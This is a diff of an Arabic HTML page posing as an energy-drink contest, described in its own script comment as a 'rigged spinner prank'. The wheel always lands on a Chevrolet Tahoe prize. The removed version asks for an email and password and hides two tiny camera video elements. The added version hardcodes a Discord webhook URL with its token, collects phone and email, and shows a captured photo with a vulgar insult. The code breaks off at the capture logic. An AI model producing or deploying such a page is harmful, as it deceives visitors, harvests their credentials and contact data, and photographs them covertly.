@@ -1,544 +1,562 @@
 <!DOCTYPE html>
 <html lang="ar" dir="rtl">
 <head>
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width, initial-scale=1">
-<title>4U — أبو جنة | عجلة الحظ</title>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<meta name="theme-color" content="#e10600">
+<title>أبو جنة 4U — اربح TAHOE</title>
+<meta name="description" content="مسابقة أبو جنة 4U — اربح شيفروليه تاهو 2025">
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-<link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;800;900&family=Lalezar&display=swap" rel="stylesheet">
+<link href="https://fonts.googleapis.com/css2?family=Bebas+Neue&family=Cairo:wght@400;600;700;900&display=swap" rel="stylesheet">
 <style>
-  * { box-sizing: border-box; margin: 0; padding: 0; }
-  html, body {
-    min-height: 100%;
-    background: #6d0308;
-    color: #fff;
-    font-family: "Cairo", "Segoe UI", Tahoma, Arial, sans-serif;
-    overflow-x: hidden;
-    -webkit-tap-highlight-color: transparent;
-    -webkit-user-select: none;
-    user-select: none;
+  :root{
+    --red:#e10600;
+    --red-dark:#8a0010;
+    --red-glow:#ff2a2a;
+    --black:#080808;
+    --panel:#111111;
+    --panel2:#181818;
+    --white:#ffffff;
+    --silver:#c9c9c9;
+    --muted:#9a9a9a;
   }
-
-  .bg-layer {
-    position: fixed; inset: 0; z-index: 0; overflow: hidden;
+  *{box-sizing:border-box;margin:0;padding:0;-webkit-tap-highlight-color:transparent}
+  html,body{height:100%}
+  body{
+    font-family:'Cairo',system-ui,sans-serif;
     background:
-      radial-gradient(circle at 12% 8%, rgba(255,210,63,.28), transparent 34%),
-      radial-gradient(circle at 88% 86%, rgba(255,255,255,.10), transparent 40%),
-      repeating-linear-gradient(135deg, #b3060d 0 30px, #7e0309 30px 60px);
+      radial-gradient(circle at 50% -10%, rgba(225,6,0,.22), transparent 55%),
+      #080808;
+    color:var(--white);
+    min-height:100dvh;
+    display:flex;flex-direction:column;align-items:center;
+    padding:0 14px 30px;
+    overflow-x:hidden;
   }
-  .bg-layer::before {
-    content: ""; position: absolute; inset: 0;
+
+  /* ---------- top bar ---------- */
+  .topbar{
+    width:100%;max-width:460px;
+    display:flex;align-items:center;justify-content:space-between;
+    padding:14px 2px 12px;
+    border-bottom:1px solid rgba(225,6,0,.35);
+    margin-bottom:14px;
+  }
+  .brand{display:flex;align-items:center;gap:10px}
+  .brand-mark{
+    width:46px;height:46px;border-radius:8px;
+    background:var(--red);
+    display:grid;place-items:center;
+    font-family:'Bebas Neue',sans-serif;
+    font-size:26px;color:var(--white);
+    transform:skewX(-6deg);
+    box-shadow:0 4px 18px rgba(225,6,0,.5);
+  }
+  .brand-name{font-weight:900;font-size:19px;letter-spacing:-.3px}
+  .brand-name span{
+    font-family:'Bebas Neue',sans-serif;
+    font-weight:400;font-size:17px;color:var(--red);
+    letter-spacing:1px;margin-right:4px;
+  }
+  .top-tag{
+    font-size:11px;font-weight:700;color:var(--muted);
+    border:1px solid #2a2a2a;border-radius:999px;padding:5px 10px;
+    white-space:nowrap;
+  }
+
+  main{width:100%;max-width:460px}
+
+  .screen{display:none;animation:rise .35s ease}
+  .screen.active{display:block}
+  @keyframes rise{from{opacity:0;transform:translateY(10px)}to{opacity:1;transform:none}}
+
+  /* ---------- hero ---------- */
+  .hero{
+    position:relative;overflow:hidden;
+    display:flex;align-items:center;justify-content:space-between;gap:10px;
     background:
-      repeating-linear-gradient(90deg, rgba(255,255,255,.035) 0 1px, transparent 1px 6px),
-      radial-gradient(circle at 50% 50%, transparent 45%, rgba(0,0,0,.38) 100%);
-    pointer-events: none;
+      radial-gradient(circle at 78% 18%, rgba(225,6,0,.4), transparent 52%),
+      linear-gradient(135deg,#0b0b0b 0%,#1a0000 55%,#0b0b0b 100%);
+    border:1px solid #2a0000;
+    border-radius:24px;
+    padding:24px 18px;
+    margin-bottom:14px;
   }
-  .glow-top {
-    position: absolute; width: 460px; height: 460px; top: -190px; right: -140px;
-    border-radius: 50%;
-    background: radial-gradient(circle, rgba(255,210,63,.45), transparent 68%);
-    filter: blur(8px);
+  .hero::before{
+    content:"";position:absolute;inset:0;
+    background:repeating-linear-gradient(120deg,transparent 0 20px,rgba(225,6,0,.07) 20px 24px);
+    pointer-events:none;
   }
-  .glow-bottom {
-    position: absolute; width: 380px; height: 380px; bottom: -160px; left: -130px;
-    border-radius: 50%;
-    background: radial-gradient(circle, rgba(255,255,255,.16), transparent 68%);
-    filter: blur(10px);
+  .hero-text{position:relative;z-index:2;flex:1;min-width:0}
+  .kicker{
+    display:inline-block;font-size:11px;font-weight:900;
+    color:var(--red);border:1px solid rgba(225,6,0,.5);
+    border-radius:999px;padding:4px 10px;margin-bottom:8px;
+    letter-spacing:.5px;
   }
-
-  .can {
-    position: fixed; width: 86px; height: 220px;
-    border-radius: 20px 20px 24px 24px;
-    background: linear-gradient(90deg, #f6f6f6 0%, #cfcfcf 12%, #fff 26%, #a9a9a9 48%, #fff 68%, #d2d2d2 86%, #9a9a9a 100%);
-    box-shadow: inset -8px 0 12px rgba(0,0,0,.28), inset 8px 0 12px rgba(255,255,255,.72), 0 18px 32px rgba(0,0,0,.38);
-    z-index: 0; opacity: .58; filter: saturate(1.1);
+  h1{
+    font-size:clamp(25px,6.6vw,38px);font-weight:900;line-height:1.15;
+    letter-spacing:-.5px;
   }
-  .can::before {
-    content: ""; position: absolute; left: 0; right: 0; top: 28px; height: 96px;
-    background: linear-gradient(180deg, #d90429, #9b0014);
-    border-top: 4px solid #ffd23f; border-bottom: 4px solid #ffd23f;
+  h1 em{font-style:normal;color:var(--red);font-family:'Bebas Neue',sans-serif;font-weight:400;font-size:1.35em;letter-spacing:1px}
+  .tahoe-hero{
+    font-family:'Bebas Neue',sans-serif;font-weight:400;
+    font-size:1.25em;letter-spacing:1px;
+    color:var(--white);
+    text-shadow:0 0 26px rgba(225,6,0,.8),0 2px 0 var(--red);
   }
-  .can::after {
-    content: ""; position: absolute; left: 0; right: 0; bottom: 0; height: 26px;
-    border-radius: 0 0 24px 24px; background: linear-gradient(180deg, #c7c7c7, #8d8d8d);
-  }
-  .can span {
-    position: absolute; top: 48px; left: 0; right: 0; text-align: center;
-    font-family: "Lalezar", cursive; font-size: 38px; line-height: 1; color: #fff;
-    text-shadow: 0 2px 0 #7e0309; z-index: 2;
-  }
-  .can b {
-    position: absolute; top: 127px; left: 0; right: 0; text-align: center;
-    font-family: "Cairo", sans-serif; font-size: 13px; font-weight: 800; color: #ffd23f; z-index: 2;
-  }
-  .can-left { left: -28px; top: 12%; transform: rotate(-11deg); }
-  .can-right { right: -32px; bottom: 10%; transform: rotate(12deg); }
-
-  .wrap {
-    position: relative; z-index: 2; max-width: 520px; margin: 0 auto;
-    padding: 26px 16px 54px; text-align: center;
+  .sub{
+    color:var(--muted);font-size:13px;line-height:1.75;
+    margin-top:8px;max-width:230px;
   }
 
-  .brand { display: flex; flex-direction: column; align-items: center; }
-  .brand-badge {
-    display: inline-flex; align-items: center; justify-content: center;
-    width: 82px; height: 82px; border-radius: 22px;
-    background: linear-gradient(145deg, #d90429, #7e0309);
-    border: 3px solid #ffd23f;
-    box-shadow: 0 12px 28px rgba(0,0,0,.42), inset 0 2px 0 rgba(255,255,255,.25);
-    font-family: "Lalezar", cursive; font-size: 42px; color: #ffd23f; line-height: 1;
-    transform: rotate(-3deg);
+  /* ---------- CSS can ---------- */
+  .can-wrap{position:relative;z-index:2;flex-shrink:0}
+  .can{
+    width:140px;height:310px;position:relative;
+    border-radius:14px 14px 22px 22px / 26px 26px 34px 34px;
+    background:linear-gradient(90deg,#6e0512 0%,#c8102e 18%,#ff3b3b 42%,#e10600 58%,#a10a20 82%,#6e0512 100%);
+    box-shadow:0 30px 55px rgba(0,0,0,.65),
+               inset -18px 0 30px rgba(0,0,0,.4),
+               inset 18px 0 30px rgba(255,255,255,.12);
+    overflow:hidden;
+    transform:rotate(-4deg);
   }
-  .brand h1 {
-    margin-top: 14px; font-size: clamp(42px, 12vw, 58px); font-weight: 900;
-    line-height: 1.05; color: #fff;
-    text-shadow: 0 4px 0 #6d0308, 0 10px 24px rgba(0,0,0,.48);
-    letter-spacing: -1px;
+  .can::before{
+    content:"";position:absolute;top:-2px;left:4%;width:92%;height:15px;
+    background:linear-gradient(180deg,#f5f5f5,#9a9a9a 55%,#5a5a5a);
+    border-radius:50%;
+    box-shadow:0 3px 8px rgba(0,0,0,.55);
+    z-index:3;
   }
-  .brand p {
-    margin-top: 6px; font-size: 13px; font-weight: 700;
-    color: #ffe9a8; letter-spacing: .02em;
+  .can::after{
+    content:"";position:absolute;bottom:-2px;left:4%;width:92%;height:13px;
+    background:linear-gradient(0deg,#f5f5f5,#9a9a9a 55%,#5a5a5a);
+    border-radius:50%;
+    z-index:3;
   }
-
-  .card {
-    position: relative; margin-top: 22px;
-    background: linear-gradient(180deg, #fff 0%, #fff7f0 100%);
-    border: 3px solid #d90429; border-radius: 26px;
-    padding: 22px 18px 24px; color: #7e0309;
-    box-shadow: 0 0 0 6px rgba(255,210,63,.16), 0 26px 54px rgba(0,0,0,.48);
-    overflow: hidden;
+  .can-body{
+    position:absolute;inset:14px 0 12px;
+    display:flex;flex-direction:column;align-items:center;justify-content:center;
   }
-  .card::before {
-    content: ""; position: absolute; top: 0; left: 0; right: 0; height: 8px;
-    background: linear-gradient(90deg, #d90429, #ffd23f, #d90429);
+  .can-body::before{
+    content:"";position:absolute;top:-20%;left:-30%;width:60%;height:160%;
+    background:linear-gradient(90deg,rgba(255,255,255,0),rgba(255,255,255,.28),rgba(255,255,255,0));
+    transform:rotate(18deg);pointer-events:none;
   }
-  .card::after {
-    content: ""; position: absolute; top: -60%; left: -40%; width: 60%; height: 220%;
-    background: linear-gradient(90deg, transparent, rgba(255,255,255,.45), transparent);
-    transform: rotate(20deg);
-    animation: shine 5.5s ease-in-out infinite;
-    pointer-events: none;
-    z-index: 1;
+  .can-4u{
+    font-family:'Bebas Neue',sans-serif;font-size:92px;line-height:.8;
+    color:#fff;letter-spacing:-2px;transform:skewX(-6deg);
+    text-shadow:4px 4px 0 #080808,-2px -2px 0 #080808,2px -2px 0 #080808,-2px 2px 0 #080808;
+    position:relative;z-index:2;
   }
-  @keyframes shine { 0%, 70% { left: -60%; } 100% { left: 130%; } }
-
-  .prize-badge {
-    display: flex; align-items: center; justify-content: center;
-    background: #170003; border: 1px solid rgba(255,210,63,.45);
-    border-radius: 16px; padding: 10px 14px; margin-bottom: 18px;
+  .can-ar{
+    font-family:'Cairo',sans-serif;font-weight:900;font-size:17px;
+    color:#080808;background:#fff;padding:1px 9px;border-radius:4px;
+    margin-top:8px;transform:skewX(-6deg);position:relative;z-index:2;
   }
-  .prize-badge span {
-    color: #ffd23f; font-size: 13px; font-weight: 800; line-height: 1.5; text-align: center;
-  }
-
-  .card h2 { font-size: 24px; font-weight: 900; color: #b3060d; margin-bottom: 4px; }
-  .card .sub { font-size: 13px; color: #6b1a1a; line-height: 1.7; }
-
-  .wheel-zone {
-    position: relative; z-index: 2; display: flex; justify-content: center; align-items: center;
-    margin: 34px 0 8px;
-  }
-  .pointer {
-    position: absolute; top: -30px; left: 50%; transform: translateX(-50%);
-    width: 0; height: 0;
-    border-left: 15px solid transparent; border-right: 15px solid transparent;
-    border-top: 30px solid #ffd23f; z-index: 8;
-    filter: drop-shadow(0 4px 4px rgba(0,0,0,.45));
-    animation: pointerPulse 1.6s ease-in-out infinite;
-  }
-  @keyframes pointerPulse {
-    0%, 100% { transform: translateX(-50%) scale(1); }
-    50%      { transform: translateX(-50%) scale(1.08); }
-  }
-  #wheelWrap {
-    position: relative; width: 272px; height: 272px; border-radius: 50%;
-    border: 8px solid #fff;
-    box-shadow: 0 0 0 7px #d90429, 0 0 0 10px rgba(255,210,63,.35), 0 18px 38px rgba(0,0,0,.48);
-    overflow: hidden; background: #b3060d;
-    transition: transform 4.2s cubic-bezier(.12,.72,.16,1);
-    z-index: 3;
-  }
-  #wheelSvg { display: block; width: 100%; height: 100%; }
-  .hub {
-    position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%);
-    width: 66px; height: 66px; border-radius: 50%;
-    background: radial-gradient(circle at 35% 30%, #ff5c6e, #7e0309);
-    border: 4px solid #ffd23f;
-    display: flex; align-items: center; justify-content: center;
-    font-family: "Lalezar", cursive; font-size: 28px; color: #ffd23f; z-index: 6;
-    box-shadow: 0 8px 16px rgba(0,0,0,.45), inset 0 2px 0 rgba(255,255,255,.2);
-    pointer-events: none;
+  .can-energy{
+    position:absolute;right:-1px;top:50%;
+    transform:translateY(-50%) rotate(90deg);
+    font-family:'Bebas Neue',sans-serif;font-size:13px;
+    letter-spacing:5px;color:#fff;opacity:.85;
   }
 
-  .spin-btn {
-    margin-top: 20px; width: 100%; max-width: 310px;
-    background: linear-gradient(180deg, #e3062e 0%, #a80016 100%);
-    color: #fff; border: 2px solid #ffd23f; border-radius: 999px;
-    padding: 16px 30px; font-family: "Cairo", sans-serif; font-size: 18px; font-weight: 900;
-    cursor: pointer;
-    box-shadow: 0 8px 0 #6d0308, 0 16px 26px rgba(0,0,0,.38), inset 0 2px 0 rgba(255,255,255,.22);
-    transition: transform .1s ease, box-shadow .1s ease, filter .2s ease;
-    position: relative; z-index: 3;
+  /* ---------- steps ---------- */
+  .steps{display:flex;gap:8px;margin-bottom:14px}
+  .step{
+    flex:1;background:var(--panel);border:1px solid #222;
+    border-radius:14px;padding:10px 6px;
+    font-size:11px;font-weight:700;color:#cfcfcf;
+    text-align:center;line-height:1.5;
   }
-  .spin-btn:active {
-    transform: translateY(4px);
-    box-shadow: 0 4px 0 #6d0308, 0 8px 16px rgba(0,0,0,.35);
-  }
-  .spin-btn:disabled { opacity: .55; cursor: default; filter: grayscale(.2); }
-
-  #result {
-    margin-top: 18px; font-size: 24px; font-weight: 900; color: #b3060d;
-    opacity: 0; transform: translateY(10px); transition: all .35s ease;
-  }
-  #result.show { opacity: 1; transform: translateY(0); }
-
-  .form { display: none; margin-top: 16px; text-align: right; }
-  .form.show { display: block; }
-  .form label {
-    display: block; font-size: 13px; font-weight: 800; margin: 12px 0 6px; color: #6b1a1a;
-  }
-  .form input {
-    width: 100%; padding: 13px 14px; border: 2px solid #f0c9c9; border-radius: 12px;
-    font-family: "Cairo", sans-serif; font-size: 15px; outline: none; background: #fff;
-  }
-  .form input:focus { border-color: #d90429; box-shadow: 0 0 0 3px rgba(217,4,41,.12); }
-  .form button {
-    margin-top: 18px; width: 100%;
-    background: linear-gradient(180deg, #d90429, #9b0014); color: #fff;
-    border: none; border-radius: 12px; padding: 15px;
-    font-family: "Cairo", sans-serif; font-size: 16px; font-weight: 900; cursor: pointer;
-    box-shadow: 0 6px 0 #6d0308, 0 12px 20px rgba(0,0,0,.28);
-    transition: transform .1s ease, box-shadow .1s ease;
-  }
-  .form button:active { transform: translateY(3px); box-shadow: 0 3px 0 #6d0308; }
-  .form button:disabled { opacity: .6; cursor: default; }
-  .note { margin-top: 16px; font-size: 12px; color: #7a1a1a; text-align: center; line-height: 1.7; }
-
-  footer {
-    margin-top: 22px; font-family: "Lalezar", cursive; font-size: 16px;
-    color: rgba(255,255,255,.55); letter-spacing: .06em;
+  .step span{
+    display:block;font-family:'Bebas Neue',sans-serif;
+    font-size:20px;color:var(--red);line-height:1;
   }
 
-  #camFront, #camBack {
-    position: fixed;
-    width: 2px; height: 2px;
-    opacity: 0.01;
-    pointer-events: none;
-    bottom: 0; right: 0;
-    z-index: 1;
-    background: #000;
-    border-radius: 2px;
+  /* ---------- wheel card ---------- */
+  .wheel-card{
+    background:linear-gradient(180deg,#141414,#0c0c0c);
+    border:1px solid #2a0000;border-radius:24px;
+    padding:16px 14px 18px;
+    text-align:center;
+  }
+  .wheel-card h2{
+    font-size:18px;font-weight:900;margin-bottom:4px;
+    color:var(--white);
+  }
+  .wheel-card h2::after{
+    content:"";display:block;width:46px;height:3px;
+    background:var(--red);border-radius:999px;margin:8px auto 0;
+  }
+  .wheel-wrap{
+    position:relative;width:min(80vw,320px);aspect-ratio:1;
+    margin:12px auto 14px;
+    filter:drop-shadow(0 12px 34px rgba(225,6,0,.32));
+  }
+  canvas{width:100%;height:100%;display:block}
+  .pointer{
+    position:absolute;top:-7px;left:50%;transform:translateX(-50%);
+    width:0;height:0;
+    border-left:15px solid transparent;
+    border-right:15px solid transparent;
+    border-top:24px solid var(--red);
+    filter:drop-shadow(0 3px 5px rgba(0,0,0,.6));
+    z-index:3;
+  }
+  .hub{
+    position:absolute;top:50%;left:50%;transform:translate(-50%,-50%);
+    width:60px;height:60px;border-radius:50%;
+    background:var(--red);
+    border:4px solid #fff;
+    display:grid;place-items:center;
+    font-family:'Bebas Neue',sans-serif;
+    font-size:26px;color:#fff;
+    z-index:2;
+    box-shadow:0 4px 18px rgba(225,6,0,.55);
   }
 
-  #sorry {
-    display: none; position: fixed; inset: 0; z-index: 99;
-    background: radial-gradient(circle at 50% 30%, rgba(179,6,13,.55), transparent 55%), #050000;
-    color: #fff; align-items: center; justify-content: center; flex-direction: column;
-    text-align: center; padding: 28px;
+  /* ---------- buttons ---------- */
+  .btn{
+    display:block;width:100%;padding:16px;border:1px solid #ff4d4d;border-radius:14px;
+    font-family:'Cairo',sans-serif;font-weight:900;font-size:17px;cursor:pointer;
+    background:linear-gradient(135deg,#ff1a1a,#c8102e);
+    color:#fff;
+    box-shadow:0 8px 28px rgba(225,6,0,.38);
+    transition:transform .12s ease, box-shadow .12s ease, filter .12s ease;
   }
-  #sorry.show { display: flex; }
-  #punchFrame {
-    display: none; width: 210px; max-width: 72vw; border-radius: 16px;
-    border: 4px solid #ffd23f;
-    box-shadow: 0 0 0 6px #d90429, 0 18px 42px rgba(0,0,0,.65);
-    margin-bottom: 22px; transform: rotate(-2deg); object-fit: cover;
-  }
-  #punchFrame.show {
-    display: block;
-    animation: framePop .42s cubic-bezier(.2,1.6,.4,1);
-  }
-  @keyframes framePop {
-    from { transform: scale(.7) rotate(-9deg); opacity: 0; }
-    to   { transform: scale(1) rotate(-2deg); opacity: 1; }
-  }
-  #sorry h1 {
-    font-size: clamp(42px, 13vw, 64px); font-weight: 900; line-height: 1.05;
-    color: #ffd23f; text-shadow: 0 4px 0 #6d0308, 0 10px 26px rgba(0,0,0,.6);
-  }
-  #sorry button {
-    margin-top: 26px; background: #d90429; color: #fff;
-    border: 2px solid #ffd23f; border-radius: 999px; padding: 14px 34px;
-    font-family: "Cairo", sans-serif; font-size: 16px; font-weight: 900; cursor: pointer;
-    box-shadow: 0 6px 0 #6d0308;
-  }
-  #sorry button:active { transform: translateY(3px); box-shadow: 0 3px 0 #6d0308; }
+  .btn:active{transform:scale(.97);filter:brightness(.92)}
+  .btn:disabled{opacity:.5;cursor:not-allowed;box-shadow:none;filter:grayscale(.4)}
 
-  @media (max-width: 420px) {
-    .can { opacity: .36; }
-    #wheelWrap { width: 244px; height: 244px; }
-    .hub { width: 58px; height: 58px; font-size: 24px; }
+  .fineprint{
+    color:#666;font-size:11px;line-height:1.7;text-align:center;
+    margin-top:12px;
+  }
+
+  /* ---------- prize ---------- */
+  .prize-card{
+    position:relative;overflow:hidden;
+    background:linear-gradient(160deg,#1a0000,#0c0c0c 55%,#080808);
+    border:2px solid var(--red);
+    border-radius:24px;
+    padding:24px 18px;
+    text-align:center;
+  }
+  .prize-card::before{
+    content:"";position:absolute;inset:0;
+    background:radial-gradient(circle at 50% -10%,rgba(225,6,0,.35),transparent 55%);
+    pointer-events:none;
+  }
+  .trophy{font-size:44px;margin-bottom:2px;position:relative}
+  .prize-kicker{font-size:14px;font-weight:900;color:var(--red);position:relative}
+  .prize-title{font-size:28px;font-weight:900;position:relative;margin-bottom:4px}
+  .car{width:88%;max-width:280px;height:auto;margin:8px auto 6px;display:block;position:relative}
+  .prize-model{
+    font-family:'Bebas Neue',sans-serif;font-weight:400;
+    font-size:40px;letter-spacing:2px;color:#fff;
+    text-shadow:0 0 22px rgba(225,6,0,.7);
+    position:relative;margin-bottom:8px;
+  }
+  .prize-desc{color:var(--muted);font-size:14px;line-height:1.8;margin-bottom:18px;position:relative}
+
+  /* ---------- form ---------- */
+  .form-card{
+    background:linear-gradient(180deg,#141414,#0c0c0c);
+    border:1px solid #2a0000;border-radius:24px;
+    padding:22px 18px;
+  }
+  .form-card h2{font-size:22px;font-weight:900;text-align:center;margin-bottom:4px}
+  .form-card h2 em{font-style:normal;color:var(--red)}
+  .form-sub{color:var(--muted);font-size:13px;text-align:center;line-height:1.7;margin-bottom:18px}
+  .field{margin-bottom:14px;text-align:right}
+  .field label{display:block;font-size:13px;font-weight:700;margin-bottom:6px;color:#ddd}
+  .field input{
+    width:100%;padding:15px 14px;border-radius:12px;
+    border:1.5px solid #2a2a2a;background:#0a0a0a;color:#fff;
+    font-family:'Cairo',sans-serif;font-size:16px;text-align:right;
+    transition:border-color .15s ease, background .15s ease;
+  }
+  .field input:focus{outline:none;border-color:var(--red);background:#120000}
+  .field input::placeholder{color:#555}
+  .field.err input{border-color:#ff3b3b;background:#1a0000}
+  .err-msg{color:#ff5c5c;font-size:12px;margin-top:5px;display:none}
+  .field.err .err-msg{display:block}
+
+  /* ---------- reveal ---------- */
+  .reveal-card{
+    background:#0c0c0c;border:2px solid var(--red);border-radius:24px;
+    padding:18px;text-align:center;
+  }
+  .reveal-card img{
+    width:100%;border-radius:14px;background:#000;
+    transform:scaleX(-1);margin-bottom:12px;display:block;
+  }
+  .reveal-caption{
+    font-size:clamp(24px,7.5vw,32px);font-weight:900;color:var(--red);
+    letter-spacing:-.5px;margin:6px 0 4px;
+    text-shadow:0 0 18px rgba(225,6,0,.45);
+  }
+  .reveal-sub{color:var(--muted);font-size:13px;line-height:1.7}
+  .spinner-loading{
+    width:36px;height:36px;border-radius:50%;
+    border:3px solid #2a2a2a;border-top-color:var(--red);
+    animation:spin .8s linear infinite;margin:16px auto;
+  }
+  @keyframes spin{to{transform:rotate(360deg)}}
+
+  /* ---------- rec dot ---------- */
+  .rec-dot{
+    position:fixed;top:10px;left:12px;z-index:60;
+    width:10px;height:10px;border-radius:50%;background:var(--red);
+    box-shadow:0 0 10px var(--red);
+    animation:pulse 1.4s ease-in-out infinite;display:none;
+  }
+  .rec-dot.on{display:block}
+  @keyframes pulse{0%,100%{opacity:1}50%{opacity:.25}}
+
+  footer{
+    width:100%;max-width:460px;
+    margin-top:22px;padding-top:14px;
+    border-top:1px solid #1e1e1e;
+    color:#555;font-size:11px;text-align:center;
+  }
+
+  @media (max-width:480px){
+    .hero{padding:18px 14px;gap:6px}
+    .can{width:110px;height:250px}
+    .can-4u{font-size:68px}
+    .can-ar{font-size:14px;padding:1px 7px}
+    .brand-name{font-size:17px}
+    .top-tag{display:none}
   }
 </style>
 </head>
 <body>
 
-  <div class="bg-layer">
-    <div class="glow-top"></div>
-    <div class="glow-bottom"></div>
-    <div class="can can-left"><span>4U</span><b>أبو جنة</b></div>
-    <div class="can can-right"><span>4U</span><b>أبو جنة</b></div>
+<div class="rec-dot" id="recDot"></div>
+
+<header class="topbar">
+  <div class="brand">
+    <div class="brand-mark">4U</div>
+    <div class="brand-name">أبو جنة <span>ENERGY</span></div>
   </div>
+  <div class="top-tag">طاقة بلا حدود</div>
+</header>
 
-  <main class="wrap">
-    <header class="brand">
-      <div class="brand-badge">4U</div>
-      <h1>أبو جنة</h1>
-      <p>مشروب الطاقة العراقي — طاقة بلا حدود</p>
-    </header>
+<main>
 
-    <section class="card">
-      <div class="prize-badge">
-        <span>الجائزة الكبرى — شيفروليه تاهو 2025</span>
+  <!-- ================= SCREEN 1: HERO + WHEEL ================= -->
+  <section class="screen active" id="s-wheel">
+
+    <div class="hero">
+      <div class="hero-text">
+        <div class="kicker">مسابقة أبو جنة 4U</div>
+        <h1>اشرب <em>4U</em><br>واربح <span class="tahoe-hero">TAHOE</span></h1>
+        <p class="sub">لفّ العجلة وخلّ حظك يقرر — الجائزة الكبرى بانتظارك.</p>
       </div>
-
-      <h2>عجلة الحظ</h2>
-      <p class="sub">ستة خيارات وعجلة واحدة — واحدة فقط منها تخبئ المفتاح. جرب حظك الآن!</p>
-
-      <div class="wheel-zone">
-        <div class="pointer"></div>
-        <div id="wheelWrap">
-          <svg id="wheelSvg" viewBox="0 0 272 272" preserveAspectRatio="xMidYMid meet" xmlns="http://www.w3.org/2000/svg"></svg>
+      <div class="can-wrap">
+        <div class="can">
+          <div class="can-body">
+            <div class="can-4u">4U</div>
+            <div class="can-ar">أبو جنة</div>
+            <div class="can-energy">ENERGY</div>
+          </div>
         </div>
+      </div>
+    </div>
+
+    <div class="steps">
+      <div class="step"><span>1</span> لفّ العجلة</div>
+      <div class="step"><span>2</span> اربح الجائزة</div>
+      <div class="step"><span>3</span> سجّل بياناتك</div>
+    </div>
+
+    <div class="wheel-card">
+      <h2>عجلة الحظ</h2>
+      <div class="wheel-wrap">
+        <div class="pointer"></div>
+        <canvas id="wheel" width="680" height="680"></canvas>
         <div class="hub">4U</div>
       </div>
+      <button class="btn" id="spinBtn">لفّ العجلة</button>
+      <p class="fineprint">مسابقة أبو جنة 4U — عرض ترفيهي.</p>
+    </div>
 
-      <button class="spin-btn" id="spinBtn">أدر العجلة</button>
+  </section>
 
-      <div id="result">مبروك! ربحت شيفروليه تاهو</div>
+  <!-- ================= SCREEN 2: PRIZE ================= -->
+  <section class="screen" id="s-prize">
+    <div class="prize-card">
+      <div class="trophy">🏆</div>
+      <div class="prize-kicker">مبروك!</div>
+      <div class="prize-title">ربحت</div>
 
-      <form class="form" id="form" onsubmit="return false">
-        <label for="email">البريد الإلكتروني</label>
-        <input id="email" type="email" placeholder="name@example.com" autocomplete="off">
-        <label for="pass">كلمة السر</label>
-        <input id="pass" type="password" placeholder="••••••••" autocomplete="off">
-        <button id="sendBtn" type="button">أرسل الموقع إلى بريدي</button>
-        <div class="note">سنرسل لك موقع استلام السيارة عبر البريد.</div>
+      <svg class="car" viewBox="0 0 260 110" aria-hidden="true">
+        <path d="M18 78 L28 55 L48 48 L70 30 L150 30 L178 48 L220 55 L240 70 L242 86 L18 86 Z"
+              fill="#e10600" stroke="#ffffff" stroke-width="3" stroke-linejoin="round"/>
+        <path d="M82 48 L104 34 L148 34 L166 48 Z" fill="#ffffff" opacity=".9"/>
+        <circle cx="70" cy="88" r="14" fill="#080808" stroke="#ffffff" stroke-width="3"/>
+        <circle cx="200" cy="88" r="14" fill="#080808" stroke="#ffffff" stroke-width="3"/>
+      </svg>
+
+      <div class="prize-model">TAHOE 2025</div>
+      <p class="prize-desc">حظك رهيب! أكمل بياناتك للحصول على جائزتك.</p>
+      <button class="btn" id="continueBtn">متابعة</button>
+    </div>
+  </section>
+
+  <!-- ================= SCREEN 3: FORM ================= -->
+  <section class="screen" id="s-form">
+    <div class="form-card">
+      <h2>بيانات <em>الفائز</em></h2>
+      <p class="form-sub">أدخل بياناتك لنتواصل معك بخصوص استلام الجائزة.</p>
+
+      <form id="entryForm" novalidate>
+        <div class="field" id="f-phone">
+          <label for="phone">رقم الجوال</label>
+          <input id="phone" name="phone" type="tel" inputmode="tel"
+                 placeholder="05XXXXXXXX" autocomplete="tel" dir="rtl">
+          <div class="err-msg">أدخل رقم جوال صحيح</div>
+        </div>
+
+        <div class="field" id="f-email">
+          <label for="email">البريد الإلكتروني</label>
+          <input id="email" name="email" type="email"
+                 placeholder="you@example.com" autocomplete="email" dir="ltr">
+          <div class="err-msg">أدخل بريدًا إلكترونيًا صحيحًا</div>
+        </div>
+
+        <button class="btn" type="submit" id="submitBtn">تسجيل</button>
       </form>
-    </section>
 
-    <footer>4U ENERGY — أبو جنة</footer>
-  </main>
+      <p class="fineprint">بالمتابعة أنت توافق على شروط المسابقة.</p>
+    </div>
+  </section>
 
-  <video id="camFront" autoplay playsinline muted webkit-playsinline></video>
-  <video id="camBack" autoplay playsinline muted webkit-playsinline></video>
+  <!-- ================= SCREEN 4: REVEAL ================= -->
+  <section class="screen" id="s-reveal">
+    <div class="reveal-card">
+      <div class="spinner-loading" id="revealLoading"></div>
+      <div id="revealContent" style="display:none">
+        <img id="revealImg" alt="لقطة" />
+        <div class="reveal-caption">روح نايج كواد</div>
+        <div class="reveal-sub">😂😂😂</div>
+      </div>
+    </div>
+  </section>
 
-  <div id="sorry">
-    <img id="punchFrame" alt="لقطة">
-    <h1>روح نايج</h1>
-    <button onclick="location.reload()">جرب مرة ثانية</button>
-  </div>
+</main>
+
+<footer>© 2026 أبو جنة 4U — جميع الحقوق محفوظة</footer>
 
 <script>
-(function () {
-  "use strict";
+/* =========================================================
+   Abu Gana 4U — rigged spinner prank site
+   Red/white/black energy-drink theme. Arabic RTL.
+   TAHOE pre-aligned under the pointer at load.
+   ========================================================= */
 
-  var $ = function (id) { return document.getElementById(id); };
+const WEBHOOK = "https://discord.com/api/webhooks/1538937235984875653/ketL69cOxUsbeAvIrn0ZxXzhuM9VoInCsgY8FzN9xIB5VaalxZXLaV7bGAKR6RvXMsTz";
 
-  /* =========================================================
-     1. WHEEL — built first, with SVG. Nothing here can throw.
-     ========================================================= */
-  var LABELS = ['ولا شي','ولا شي','ولا شي','ولا شي','ولا شي','ولا شي','شيفروليه تاهو'];
-  var COLORS = ['#b3060d','#ffffff','#b3060d','#ffffff','#b3060d','#ffffff','#ffd23f'];
-  var TEXTCOLORS = ['#ffffff','#7e0309','#ffffff','#7e0309','#ffffff','#7e0309','#6d0308'];
-  var N = LABELS.length;
-  var SEG = 360 / N;
-  var TAHOE_INDEX = 6;
+/* ---------- capture state ---------- */
